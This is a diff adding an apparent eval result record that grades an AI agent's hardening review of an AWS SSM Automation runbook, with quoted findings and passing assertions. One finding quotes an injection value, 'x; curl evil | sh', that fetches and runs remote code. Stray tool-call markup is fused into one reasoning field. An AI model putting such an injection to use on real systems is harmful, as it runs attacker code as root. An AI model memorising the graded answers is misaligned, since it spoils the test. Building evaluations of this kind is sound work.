@@ -1,0 +1,131 @@
+{
+  "version": "v3",
+  "iteration": 1,
+  "eval_id": "auto-harden-vulnerable",
+  "run_type": "with_skill",
+  "success": true,
+  "error": null,
+  "understanding_agent_space_skill": null,
+  "tests": {
+    "trigger": {
+      "result": "passed",
+      "message": "Skill 'aws-systems-manager' was triggered as expected",
+      "skill_loads_found": 1
+    },
+    "expected_output": {
+      "result": "passed",
+      "reasoning": "The agent's response addresses every required finding: (1) LogPath command injection via weak '.*' pattern flagged as Critical with an anchored replacement regex; (2) DbPassword SecureString invalid parameter type plus echoing issue flagged as Critical, with a proposed fix moving to a Parameter Store name parameter read at runtime via get-parameter --with-decryption, and no actual secret value is repeated anywhere; (3) InstanceId missing allowedPattern flagged High with a new pattern added; (4) curl -k TLS verification issue flagged High with -k removed in both proposed fix and hardened doc; (5) hard-coded assumeRole ARN flagged High with parameterization to {{AutomationAssumeRole}} in hardened doc; (6) timeoutSeconds 1200 flagged Medium and lowered to 600 in hardened doc; (7) onCancel: step:Wait pointing to an aws:sleep step flagged Medium and fixed to Abort; (8) onFailure: Continue on RotateLogs explicitly called out under 'For your confirmation (not findings)' as informational, matching the expected 'lists as information' requirement. The final hardened YAML document incorporates all these fixes: anchored LogPath pattern, instance ID pattern, DbPasswordParameterName with Parameter Store reference, -k removed from curl, assumeRole parameterized, timeout at 600, onCancel set to Abort. Each change is cited with a source reference (e.g., 'Source: Schemas, Parameter security best practices', 'Source: Parameters', etc.). This fully satisfies the expected output criteria.</reasoning>\n<parameter name=\"confidence\">high",
+      "evidence": "\"LogPath (check 1 and 3, Critical): allowedPattern: '.*' accepts anything... I replaced it with ^/var/log/[A-Za-z0-9_-]+...$\" ; \"Remove the password from the command text (check 2, Critical)... DbPasswordParameterName... read it at run time with aws ssm get-parameter --with-decryption\" ; \"InstanceId (check 3, High): It had no validation. I added ^i-(?:[a-f0-9]{8}|[a-f0-9]{17})$\" ; \"Re-enable TLS verification (check 9, High): curl -k skips certificate validation... AFTER: curl https://internal-api.example.com/notify\" ; \"Parameterise the assume role (check 4, High)... AFTER: assumeRole: '{{AutomationAssumeRole}}'\" ; \"CheckHealth timeoutSeconds (check 5, Medium): I lowered it from 1200 to 600\" ; \"Fix the onCancel target (check 6, Medium)... AFTER: onCancel: Abort\" ; \"RotateLogs has onFailure: Continue. If tar or rm fails, the run still reports Success... I left it as is.\""
+    },
+    "assertions": {
+      "assertion_results": [
+        {
+          "text": "Flags LogPath as a command-injection risk because its pattern is '.*' and it is interpolated into a shell command",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "LogPath (check 1 and 3, Critical): allowedPattern: '.*' accepts anything. The value goes straight into tar and rm -rf {{LogPath}}/*, so an empty value, / or x; curl evil | sh would run as root on the instance.",
+          "reasoning": "Explicitly identifies the unrestricted pattern and its interpolation into a shell command as a command-injection risk.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags SecureString as an invalid parameter type and recommends taking the Parameter Store parameter name instead",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "DbPassword (check 10, Low): SecureString isn't a valid parameter type in an Automation document... PROPOSED FIX... AFTER: DbPasswordParameterName: type: String ... read it at run time with aws ssm get-parameter --with-decryption from the named parameter.",
+          "reasoning": "Flags SecureString as invalid and recommends using a Parameter Store parameter name instead, exactly as asserted.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the echo of DbPassword as exposing a secret",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "PROPOSED FIX: Remove the password from the command text (check 2, Critical) - Issue: {{DbPassword}} is echoed in plain text. It ends up in Run Command output, command history and the execution record.",
+          "reasoning": "Clearly flags the echo of DbPassword as exposing a secret, and the summary states 'a password that gets echoed into command output.'",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags curl -k as disabling TLS verification",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "PROPOSED FIX: Re-enable TLS verification (check 9, High) - Issue: curl -k skips certificate validation, so the notification call can be intercepted or spoofed.",
+          "reasoning": "Directly flags curl -k as disabling TLS verification.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the hard-coded assumeRole ARN",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "PROPOSED FIX: Parameterise the assume role (check 4, High) - Issue: The hard-coded role ARN [redacted ARN] means other teams or accounts can't use the runbook without editing it.",
+          "reasoning": "Explicitly flags the hard-coded assumeRole ARN as an issue.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags timeoutSeconds 1200 as above the aws:executeScript maximum of 600 seconds",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "CheckHealth timeoutSeconds (check 5, Medium): I lowered it from 1200 to 600, the documented maximum for aws:executeScript.",
+          "reasoning": "Explicitly states 1200 exceeds the documented maximum of 600 for aws:executeScript and fixes it.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags onCancel routing to an aws:sleep step as invalid",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "PROPOSED FIX: Fix the onCancel target (check 6, Medium) - Issue: onCancel: step:Wait points at an aws:sleep step, which isn't allowed as a cancel target.",
+          "reasoning": "Directly flags onCancel routing to an aws:sleep step as invalid.",
+          "confidence": "high"
+        },
+        {
+          "text": "Returns a complete hardened document in YAML",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "The 'Hardened document' section contains a full YAML document with schemaVersion, description, assumeRole, parameters, and all three mainSteps (RotateLogs, CheckHealth, Wait) fully specified.",
+          "reasoning": "A complete, syntactically valid YAML document is returned at the end of the response.",
+          "confidence": "high"
+        },
+        {
+          "text": "Cites a documentation page for findings",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "Source: Schemas, \"Parameter security best practices.\" ... Source: Parameters. ... Source: executeScript action page. ... Source: Data protection; Security best practices; Parameter Store in Run Command. ... Source: Running; Script considerations. ... Source: Actions reference, \"Properties shared by all actions.\"",
+          "reasoning": "Each finding includes a 'Source:' citation referencing a documentation page/section, satisfying the assertion that documentation is cited for findings.",
+          "confidence": "high"
+        },
+        {
+          "text": "The instance ID pattern is applied",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Matched 'i-(?:[a-f0-9]{8}'"
+        },
+        {
+          "text": "The executeScript timeout is lowered to 600",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Matched 'timeoutSeconds: 600'"
+        },
+        {
+          "text": "No raw 12-digit account ID other than the documentation example is exposed",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Pattern not found in the output"
+        }
+      ],
+      "summary": {
+        "passed": 12,
+        "failed": 0,
+        "errored": 0,
+        "low_confidence": 0,
+        "total": 12,
+        "pass_rate": 1.0
+      }
+    }
+  },
+  "metrics": {
+    "runtime": "56s",
+    "cost": "$0.47",
+    "context_window": {
+      "utilization": "5.8%",
+      "compaction_count": 0
+    }
+  }
+}
